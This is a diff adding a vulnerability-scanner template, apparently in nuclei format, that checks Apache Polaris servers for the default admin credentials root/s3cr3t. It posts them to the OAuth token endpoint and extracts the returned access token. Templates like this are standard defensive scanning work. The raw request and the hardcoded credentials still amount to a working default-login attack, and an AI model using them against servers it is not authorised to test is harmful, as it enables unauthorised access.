@@ -1,0 +1,44 @@
+id: apache-polaris-default-login
+name: Apache Polaris - Default Login
+author: icarot
+severity: high
+description: The Apache Polaris server is configured with default administrative credentials, allowing an attacker to perform unauthorized operations. This template verifies the use of the default username root and password s3cr3t.
+tags:
+- apache
+- polaris
+- default-login
+- vuln
+- nuclei
+references:
+- https://github.com/apache/polaris
+info:
+  imported-from: nuclei
+requests:
+- raw:
+  - 'POST /api/catalog/v1/oauth/tokens HTTP/1.1
+
+    Host: {{Host}}
+
+    Content-Type: application/x-www-form-urlencoded
+
+
+    grant_type=client_credentials&client_id={{username}}&client_secret={{password}}&scope=PRINCIPAL_ROLE:ALL'
+  attack: pitchfork
+  payloads:
+    username:
+    - root
+    password:
+    - s3cr3t
+  redirects: false
+  matchers-condition: or
+  matchers:
+  - type: dsl
+    condition: and
+    dsl:
+    - status_code == 200
+    - contains_all(body, "access_token", "token_type", "issued_token_type", "expires_in")
+  extractors:
+  - type: json
+    name: accessToken
+    json:
+    - access_token
